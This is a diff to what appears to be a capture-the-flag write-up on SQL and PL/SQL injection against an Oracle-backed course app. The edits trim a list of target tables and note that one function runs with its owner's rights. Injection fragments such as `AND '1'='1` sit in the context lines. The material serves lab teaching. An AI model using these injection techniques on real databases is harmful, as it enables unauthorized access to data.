@@ -63,7 +63,7 @@ WHERE table_name NOT IN ('USERS','STUDENTS','COURSES','ENROLLMENTS','AUDIT_LOGS'
 AND ROWNUM<=5 AND '1'='1
 
 -- Target tables of interest for CTF flags and configurations:
--- FLAGS, AUDIT_LOGS, CONFIG_STORE, ADMIN_SECRETS, FAKE_FLAGS, SYSTEM_HINTS, FLAG_ARCHIVE, PLSQL_VAULT
+-- FLAGS, AUDIT_LOGS, CONFIG_STORE, ADMIN_SECRETS, FAKE_FLAGS, SYSTEM_HINTS, FLAG_ARCHIVE
 ```
 
 ---
@@ -144,7 +144,7 @@ WHERE config_key='app_version' AND '1'='1
 
 ## 8. PL/SQL Injection – Flag 4 (course_lookup.php)
 
-`FN_COURSE_LOOKUP` runs `SELECT course_name FROM COURSES WHERE course_code = '<input>'` with `EXECUTE IMMEDIATE ... INTO` one variable. The payload goes in `?code=`, the query has one VARCHAR2 column, and it must return exactly one row.
+`FN_COURSE_LOOKUP` runs `SELECT course_name FROM COURSES WHERE course_code = '<input>'` with `EXECUTE IMMEDIATE ... INTO` one variable. The payload goes in `?code=`, the query has one VARCHAR2 column, and it must return exactly one row. The function runs as its owner, `DBS401_VAULT`, so `USER_TABLES` lists a different schema here than it does in `search.php`.
 
 ```sql
 -- Confirm the injection: a lone quote breaks the dynamic SQL, a closed one works
